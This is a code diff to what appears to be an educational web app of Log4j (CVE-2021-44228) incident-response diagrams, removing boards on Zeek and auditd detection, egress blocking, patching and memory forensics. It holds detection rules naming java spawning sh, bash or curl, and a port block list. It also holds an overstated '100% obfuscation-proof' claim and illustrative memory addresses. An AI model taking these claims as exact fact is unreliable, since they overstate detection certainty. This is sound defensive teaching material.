-    chalkHint: 'Hover boxes to inspect exact Zeek fields and Linux auditd execve rules.',
-    header: 'STEP 3 · ZEEK OUTBOUND DIRECTORY TELEMETRY & LINUX AUDITD EXECVE',
-    footer: 'Reference: CISA Log4j DFIR Guidance & Linux auditd Syscall 59 Monitoring',
-    p: 'l43',
-    r1: [
-      { id: 'l43-jvm', label: 'APP-JVM-01\n10.20.40.22\njava PID 4418', stroke: PAL.amber, fill: PAL.amberFill, tip: { kind: 'memory', title: 'Affected Workload', module: 'DMZ App Tier', fields: [{ key: 'User', value: 'appuser (uid=1001)' }], explain: 'Java billing server unexpectedly performs external lookup and process spawn.' } },
-      { id: 'l43-zeek', label: 'Zeek Network Log\nOutbound TCP/1389\njavaNamingReference', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'Network Egress Signal', module: 'Zeek LDAP/RMI', fields: [{ key: 'Dest', value: '198.51.100.42:1389' }], explain: 'Web microservices should never open external LDAP or RMI sessions.' } },
-      { id: 'l43-aud', label: 'Linux auditd\nsyscall=59 execve\njava -> /bin/sh', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'detect', title: 'Kernel Process Signal', module: 'Linux auditd', fields: [{ key: 'Parent', value: 'java (4418)' }, { key: 'Child', value: 'sh (5102)' }], explain: 'High-fidelity indicator of post-exploitation code execution.' } },
-    ],
-    a12: { cap: 'Egress Lookup', stroke: PAL.sky },
-    a23: { cap: 'Spawns Shell', stroke: PAL.crimson },
-    a34: { cap: 'Correlate P1', stroke: PAL.crimson },
-    a45: { cap: 'Contain & Rebuild', stroke: PAL.emerald },
-    r2Right: { id: 'l43-p1', label: 'Confirmed Breach\nSeparates Scans\nFrom Real RCE', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'detect', title: 'High-Fidelity Triage', module: 'SIEM / SOAR', fields: [{ key: 'Priority', value: 'P1 Critical' }], explain: 'Eliminates alert fatigue from massive Internet-wide scanning.' } },
-    r2Mid: { id: 'l43-ir', label: 'Immediate Action\nIsolate Host +\nCapture Memory', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Incident Containment', module: 'IR Team', fields: [{ key: 'Next', value: 'Re-image + Rotate keys' }], explain: 'Stops lateral movement and preserves forensic evidence.' } },
-    stickyBox: { id: 'l43-note', label: 'GOLDEN RULE:\njava -> sh/bash/curl\nin auditd execve is\n100% obfuscation-proof!', tip: { kind: 'note', title: 'Behavioral Advantage', module: 'Linux DFIR', fields: [{ key: 'Syscall', value: '59 (execve)' }], explain: 'Focuses on attacker outcome rather than fragile HTTP syntax.' } },
-  }),
-
-  'step-4': makeOrthogonalBoard({
-    sectionKey: 'step-4',
-    boardBadge: 'WHITEBOARD #4 · CISA ED 22-02 HARDENING & AIRLOCK',
-    title: 'Permanent Eradication: Log4j 2.17.1+ + Egress Airlock + Clean Re-Image',
-    subtitle: 'Layered controls closing CVE-2021-44228 and future server-side lookup risks',
-    chalkHint: 'Hover boxes to inspect egress ports, patch version, and post-breach rotation.',
-    header: 'STEP 4 · CISA ED 22-02 REMEDIATION & ZERO-TRUST EGRESS AIRLOCK',
-    footer: 'Reference: CISA Emergency Directive 22-02 & Apache Log4j 2.17.1+ Release Notes',
-    p: 'l44',
-    r1: [
-      { id: 'l44-fw', label: 'Egress Airlock\nBlock TCP 389/636\n1389/1099 Outbound', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'Immediate Network Barrier', module: 'DMZ Firewall', fields: [{ key: 'Scope', value: 'All Web & App Subnets' }], explain: 'Neutralizes remote directory callbacks even before patching finishes.' } },
-      { id: 'l44-up', label: 'Upgrade Log4j2\nlog4j-core 2.17.1+\nLookups Removed', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Root-Cause Fix', module: 'Apache Log4j2', fields: [{ key: 'Version', value: '>= 2.17.1 (2.23+ LTS)' }], explain: 'Treats every logged message strictly as literal text.' } },
-      { id: 'l44-reb', label: 'Rebuild & Rotate\nClean Image +\nNew DB/API Keys', stroke: PAL.amber, fill: PAL.amberFill, tip: { kind: 'detect', title: 'Post-Breach Eradication', module: 'IR Playbook', fields: [{ key: 'Action', value: 'Re-image + Secret rotation' }], explain: 'Removes persistence and revokes any stolen environment variables.' } },
-    ],
-    a12: { cap: 'Deploy Patch', stroke: PAL.emerald },
-    a23: { cap: 'Eradicate Host', stroke: PAL.amber },
-    a34: { cap: 'Lock Pipeline', stroke: PAL.emerald },
-    a45: { cap: 'Verified Safe', stroke: PAL.emerald },
-    r2Right: { id: 'l44-ci', label: 'CI/CD SBOM Gate\nDeny log4j-core\n< 2.17.1 Builds', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Regression Prevention', module: 'DevSecOps', fields: [{ key: 'Check', value: 'Automated SCA policy' }], explain: 'Prevents vulnerable transitive libraries from ever re-entering builds.' } },
-    r2Mid: { id: 'l44-ok', label: 'Hardened App Tier\nLiteral Logs Only\nEgress + auditd ON', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Resilient Architecture', module: 'Zero-Trust DMZ', fields: [{ key: 'Status', value: 'CISA ED 22-02 Compliant' }], explain: 'Combines patched libraries, egress isolation, and kernel monitoring.' } },
-    stickyBox: { id: 'l44-note', label: 'IF COMPROMISED:\nPatching alone is NOT\nenough — re-image host\n& rotate all secrets!', tip: { kind: 'note', title: 'Incident Recovery Rule', module: 'DFIR', fields: [{ key: 'Reason', value: 'Env vars & cloud tokens exposed' }], explain: 'Always assume accessible credentials were read if java spawned a shell.' } },
-  }),
-
-  'memory-forensics': makeOrthogonalBoard({
-    sectionKey: 'memory-forensics',
-    boardBadge: 'WHITEBOARD #5 · JVM RUNTIME LOG4J STATE COMPARISON',
-    title: 'Memory & Bytecode Diff: Log4j 2.14.1 Active Lookup vs. 2.17.1+ Literal Mode',
-    subtitle: 'Comparing vulnerable JndiLookup runtime state against patched literal-only execution',
-    chalkHint: 'Hover boxes to inspect exact JVM memory addresses and hardened states.',
-    header: 'MEMORY FORENSICS · LOG4J 2.14.1 JNDILOOKUP VS. 2.17.1+ LITERAL LOGGING',
-    footer: 'Reference: JVM PID 4418 Runtime Classpath Audit on APP-JVM-01',
-    p: 'l4m',
-    r1: [
-      { id: 'l4m-old', label: '0x7F9A11200000\nlog4j-core 2.14.1\nJndiLookup=ENABL', stroke: PAL.crimson, fill: PAL.crimsonFill, tip: { kind: 'memory', title: 'Vulnerable Bytecode', module: 'log4j-core', fields: [{ key: 'State', value: 'formatMsgNoLookups=false' }], explain: 'Actively evaluates untrusted lookup expressions in log messages.' } },
-      { id: 'l4m-ref', label: '0x7F9A11480000\nClassLoader State\njavaNamingRef', stroke: PAL.amber, fill: PAL.amberFill, tip: { kind: 'memory', title: 'Remote Lookup State', module: 'JVM Heap', fields: [{ key: 'Egress', value: 'TCP/1389 external-dir' }], explain: 'Attempts to resolve unverified external naming attributes.' } },
-      { id: 'l4m-aud', label: 'Runtime SBOM Audit\nClasspath Check +\nZeek + auditd', stroke: PAL.sky, fill: PAL.skyFill, tip: { kind: 'detect', title: 'Verification Plane', module: 'DFIR / TVM', fields: [{ key: 'Scope', value: 'All running JVMs' }], explain: 'Detects both loaded vulnerable classes and anomalous runtime behavior.' } },
-    ],
-    a12: { cap: 'Triggers Lookup', stroke: PAL.crimson },
-    a23: { cap: 'Blue-Team Audit', stroke: PAL.sky },
-    a34: { cap: 'Upgrade JAR', stroke: PAL.emerald },
-    a45: { cap: 'Verify Airlock', stroke: PAL.emerald },
-    r2Right: { id: 'l4m-new', label: '0x7F9A11640000\nLOG4J_2_17_LITER\nLookups Removed', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'memory', title: 'Patched Bytecode', module: 'log4j-core 2.17.1+', fields: [{ key: 'Mode', value: 'Literal text only' }], explain: 'Never evaluates message strings as directory commands.' } },
-    r2Mid: { id: 'l4m-ok', label: 'Hardened Runtime\nEgress Blocked +\nClean Container', stroke: PAL.emerald, fill: PAL.emeraldFill, tip: { kind: 'detect', title: 'Verified Safe State', module: 'Production Tier', fields: [{ key: 'Status', value: 'CVE-2021-44228 Closed' }], explain: 'Combines patched JVM runtime with strict network egress controls.' } },
-    stickyBox: { id: 'l4m-note', label: 'MEMORY TAKEAWAY:\nData must NEVER be\nevaluated as code in\na logging library!', tip: { kind: 'note', title: 'Architectural Principle', module: 'Secure Engineering', fields: [{ key: 'Fix', value: 'Literal logging + Egress airlock' }], explain: 'Loggers must remain strictly passive sinks for untrusted input.' } },
-  }),
+  briefing: briefing(),
+  'step-1': step1(),
+  'step-2': step2(),
+  'step-3': step3(),
+  'step-4': step4(),
+  'memory-forensics': memory(),
 };
